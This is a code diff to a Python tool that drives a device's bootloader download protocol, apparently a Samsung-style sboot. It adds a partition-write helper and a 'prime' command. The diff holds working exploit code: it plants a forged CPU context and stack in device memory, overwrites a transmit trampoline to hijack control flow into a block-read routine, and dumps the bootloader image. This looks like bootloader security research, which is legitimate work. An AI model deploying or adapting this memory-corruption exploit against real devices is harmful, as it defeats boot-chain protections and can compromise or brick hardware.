@@ -236,6 +236,22 @@ class Session:
                                    raw=raw)
         return result if raw else target + len(data)
 
+    def put(self, size, dst, last, head=b""):
+        """Normal download-path partition write (op 102/2 + data + 102/3)."""
+        self.cmd(100, 5, (BIG_BLOCK,))
+        self.cmd(102, 2, (size,))
+        sent = 0
+        while sent < size:
+            block = bytearray(BIG_BLOCK)
+            if sent < len(head):
+                chunk = head[sent:sent + BIG_BLOCK]
+                block[:len(chunk)] = chunk
+            self.d.out(bytes(block), timeout=60000)
+            self.d.inp(8, timeout=60000)
+            sent += BIG_BLOCK
+        return self.cmd(102, 3, (0, size, 0, dst[0], dst[1], last),
+                        timeout=60000)
+
     # --- read primitive ----------------------------------------------------
     def read_window(self, n):
         if n > 0x2000:
@@ -699,6 +715,68 @@ def action_dump(port, addr, length, trace=False):
     return 0
 
 
+def action_prime(port, trace=False):
+    """Prime the UFS path with a normal CACHE write, then dump a blk_bread.
+
+    Read-only after the CACHE write: the dump goes through TX-B (not hijacked)
+    from the read buffer.
+    """
+    session = Session(port, trace)
+    session.handshake()
+    cache = session.part(b"CACHE")
+    print(f"[prime] CACHE partition id pair {cache}", flush=True)
+    pattern = bytes(range(256)) * 2
+    ret = session.put(len(pattern), cache, 0, head=pattern)
+    print(f"[prime] normal-path CACHE write returned {ret:#x}", flush=True)
+
+    ctx = bytearray(0x110)
+    for off, value in ((0x00, 0xC5400000), (0x08, 0), (0x10, 0x14000),
+                       (0x18, 0x400), (0xF0, 0xF48BE174), (0xF8, STACK_ADDR),
+                       (0x100, BLK_BREAD), (0x108, SPSR_EL1H_MASKED)):
+        struct.pack_into("<Q", ctx, off, value)
+    stack = bytearray(0x20)
+    struct.pack_into("<Q", stack, 0x08, RESET_STUB)
+
+    session.enter_compressed()
+    cursor = 0
+    cursor = session.write_mem(cursor, CTX_ADDR, bytes(ctx))
+    cursor = session.write_mem(cursor, STACK_ADDR, bytes(stack))
+    cursor = session.write_mem(cursor, REPLY_PTR,
+                               struct.pack("<Q", CTX_ADDR)[:6])
+    cursor = session.write_mem(cursor, 0xF4F00366,
+                               struct.pack("<Q", 0xC5400000)[:6])
+    session.reset_cursor()
+    try:
+        session.write_mem(0, TX_TRAMPOLINE,
+                          struct.pack("<Q", CONTEXT_RESTORE), raw=True)
+    except Exception:
+        pass
+    for _ in range(6):
+        try:
+            session.d.out(pkt(102, 0), timeout=5000)
+            first = session.d.inp(8, timeout=6000)
+        except Exception as exc:
+            print(f"[prime] transport ended: {type(exc).__name__}", flush=True)
+            return 1
+        if first[:4] == b"\x66\x00\x00\x00":
+            continue
+        data = first
+        try:
+            data += session.d.inp(0x400 - 8, timeout=10000)
+        except Exception:
+            pass
+        print(f"[prime] received {len(data)} bytes")
+        for off in range(0, min(len(data), 0x40), 16):
+            print(f"  {off:#04x}: {data[off:off + 16].hex(' ')}")
+        local = Path(__file__).resolve().parent.parent / "firmware" / "sboot.bin"
+        expected = local.read_bytes()[:len(data)] if local.is_file() else b""
+        print(f"[prime] vs local sboot.bin: "
+              f"{'MATCH' if data == expected else 'MISMATCH'}")
+        return 0
+    print("[prime] no data")
+    return 1
+
+
 def main():
     ap = argparse.ArgumentParser(description=__doc__,
                                  formatter_class=argparse.RawDescriptionHelpFormatter)
@@ -723,6 +801,7 @@ def main():
     dumpw = sub.add_parser("dump")
     dumpw.add_argument("addr", type=lambda v: int(v, 0))
     dumpw.add_argument("length", type=lambda v: int(v, 0))
+    sub.add_parser("prime")
     read = sub.add_parser("read")
     read.add_argument("addr", type=lambda v: int(v, 0))
     read.add_argument("length", type=lambda v: int(v, 0))
@@ -756,6 +835,8 @@ def main():
             return action_mmu_signal(args.port, args.trace, unmasked=True)
         if args.cmd == "dump":
             return action_dump(args.port, args.addr, args.length, args.trace)
+        if args.cmd == "prime":
+            return action_prime(args.port, args.trace)
         if args.cmd == "marker":
             return action_marker(args.port, args.trace)
         return action_read(args.port, args.addr, args.length, args.compare,
